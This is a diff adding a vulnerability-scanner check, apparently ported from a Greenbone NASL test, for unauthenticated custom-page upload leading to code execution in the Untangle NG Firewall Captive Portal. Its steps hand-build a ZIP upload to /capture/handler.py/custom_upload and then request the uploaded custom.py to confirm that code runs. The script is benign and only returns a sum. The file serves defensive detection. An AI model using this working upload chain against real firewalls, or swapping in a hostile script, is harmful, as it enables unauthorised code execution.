@@ -1,0 +1,121 @@
+# Untangle NG Firewall Captive Portal unauthenticated custom page upload (no CVE)
+#
+# The Captive Portal handler (/capture/handler.py) exposes custom_upload, which accepts a ZIP archive for the "Custom"
+# capture page and extracts it into /capture/custom_<appid>/ without checking that the caller is authenticated. A custom.py
+# script in that archive is then run by the web server when it is requested (mod_python publisher: index(req, ...)).
+# custom_upload first empties the target directory (custom_remove), so a probe with a real application id would erase the
+# administrator's own custom page.
+#
+# Detection (QoD 97, real exploitation, benign, destructive tag): POST a stored ZIP holding a fixed custom.py to
+# /capture/handler.py/custom_upload with a per-run random application id ("noctis<hex>", so no real custom page is touched),
+# then GET /capture/custom_<id>/custom.py?a=<A>&b=<B>. custom.py answers NOCTIS<A+B>END, a sum computed from two random
+# numbers that only appear in the query. Afterwards custom_remove empties
+# the directory again (an empty custom_<id> directory stays on the target).
+#
+# Ported from OpenVAS/Greenbone NASL gb_untangle_rce_07_15.nasl (GPL-2.0-only); handler source (untangle/ngfw_src,
+# captive-portal/.../capture/handler.py) read to build the request. Improvements: random application id and clean-up
+# instead of overwriting appid candidates, computed marker instead of the `id` output, no OS command run.
+uid: 2b9a6ef0-6e30-4ec5-b1d9-3101df667837
+name: "Untangle NG Firewall Captive Portal unauthenticated custom page upload code execution"
+description: |
+  The Captive Portal handler of the Untangle NG Firewall accepts the upload of a ZIP archive with a custom capture page
+  without authentication, and runs the custom.py script it contains when the script is requested. An unauthenticated
+  attacker can use it to execute arbitrary Python code on the firewall.
+
+  This check uploads a ZIP archive with a small custom.py script, under a random application id, to
+  /capture/handler.py/custom_upload, then requests the script with two random numbers. The script answers with their sum,
+  which is reported only when it comes back: the upload was accepted without a login and the code was run. The check then
+  asks the handler to remove the uploaded files. It writes a temporary file and a directory on the target, so it only runs
+  when destructive tests are allowed.
+cves: []
+severity: critical
+category: rce
+confidence_base: 0.30
+tags: [untangle, ng-firewall, captive-portal, file-upload, rce, intrusive, destructive]
+services: [http, https]
+author: noctis
+version: "1.0.0"
+references:
+  - "https://github.com/untangle/ngfw_src"
+
+steps:
+  # Whole multipart request as hex. Stored (method 0) ZIP with one entry custom.py (117 bytes, CRC-32 6cbd963f):
+  #   def index(req, a="0", b="0"): ... return "NOCTIS" + str(int(a) + int(b)) + "END"
+  - id: gen
+    action: script
+    code: |
+      let a = rand_int(100000, 999999);
+      let b = rand_int(100000, 999999);
+      let appid = "noctis" + rand_hex(6);
+      let data = "64656620696e646578287265712c20613d2230222c20623d223022293a0a202020207265712e636f6e74656e745f74797065203d2022746578742f706c61696e220a2020202072657475726e20224e4f4354495322202b2073747228696e74286129202b20696e7428622929202b2022454e44220a";
+      let crc = "3f96bd6c";
+      let size = p32le(117);
+      let ename = hexstr("custom.py");
+      let local = "504b0304" + "1400" + "0000" + "0000" + "0000" + "2100" + crc + size + size + p16le(9) + "0000" + ename + data;
+      let central = "504b0102" + "1400" + "1400" + "0000" + "0000" + "0000" + "2100" + crc + size + size + p16le(9) + "0000" + "0000" + "0000" + "0000" + "00000000" + "00000000" + ename;
+      let eocd = "504b0506" + "0000" + "0000" + "0100" + "0100" + p32le(46 + 9) + p32le(30 + 9 + 117) + "0000";
+      let boundary = "----------------------------noctis" + rand_hex(6);
+      let head = "--" + boundary + "\r\nContent-Disposition: form-data; name=\"upload_file\"; filename=\"custom.zip\"\r\nContent-Type: application/unknown\r\n\r\n";
+      let mid = "\r\n--" + boundary + "\r\nContent-Disposition: form-data; name=\"appid\"\r\n\r\n" + appid + "\r\n--" + boundary + "--\r\n";
+      let body = hexstr(head) + local + central + eocd + hexstr(mid);
+      let req = "POST /capture/handler.py/custom_upload HTTP/1.0\r\nHost: " + target_host + "\r\nAccept: */*\r\nContent-Type: multipart/form-data; boundary=" + boundary + "\r\nContent-Length: " + (strlen(body) / 2) + "\r\nConnection: close\r\n\r\n";
+      #{ appid: appid, a: a, b: b, marker: "NOCTIS" + (a + b) + "END", req: hexstr(req) + body }
+    store_as: g
+
+  - id: init-up
+    action: set_var
+    var_name: up
+    var_value: {connected: false, banner: "", response_hex: ""}
+
+  - id: init-run
+    action: set_var
+    var_name: run
+    var_value: {status: 0, body: ""}
+
+  - id: upload
+    action: tcp_dialogue
+    port: "{{port}}"
+    read_banner: false
+    timeout_secs: 10
+    send_hex: "{{g.req}}"
+    store_as: up
+
+  - id: settle
+    action: sleep
+    duration_ms: 1000
+
+  - id: fetch
+    action: http_request
+    method: GET
+    path: "/capture/custom_{{g.appid}}/custom.py?a={{g.a}}&b={{g.b}}"
+    port: "{{port}}"
+    tls_insecure: true
+    follow_redirects: false
+    timeout_secs: 15
+    store_as: run
+
+  # Clean-up: empties /capture/custom_<appid>/ again (custom_remove).
+  - id: cleanup
+    action: http_request
+    method: POST
+    path: "/capture/handler.py/custom_remove"
+    port: "{{port}}"
+    tls_insecure: true
+    follow_redirects: false
+    timeout_secs: 10
+    headers:
+      Content-Type: "application/x-www-form-urlencoded"
+    body: "custom_file=noctis&appid={{g.appid}}"
+    store_as: rm
+
+  - id: confirm
+    action: match
+    source: run.body
+    pattern: "NOCTIS[0-9]+END"
+    condition: "run.status == 200 && stridx(run.body, g.marker) >= 0"
+    on_match:
+      finding:
+        confidence_delta: 0.67
+        qod: 97
+        evidence: "Unauthenticated POST /capture/handler.py/custom_upload with a ZIP holding custom.py (appid {{g.appid}}); GET /capture/custom_{{g.appid}}/custom.py?a={{g.a}}&b={{g.b}} ran it and returned the computed marker {{g.marker}}. The files were removed with custom_remove afterwards."
+      stop: true
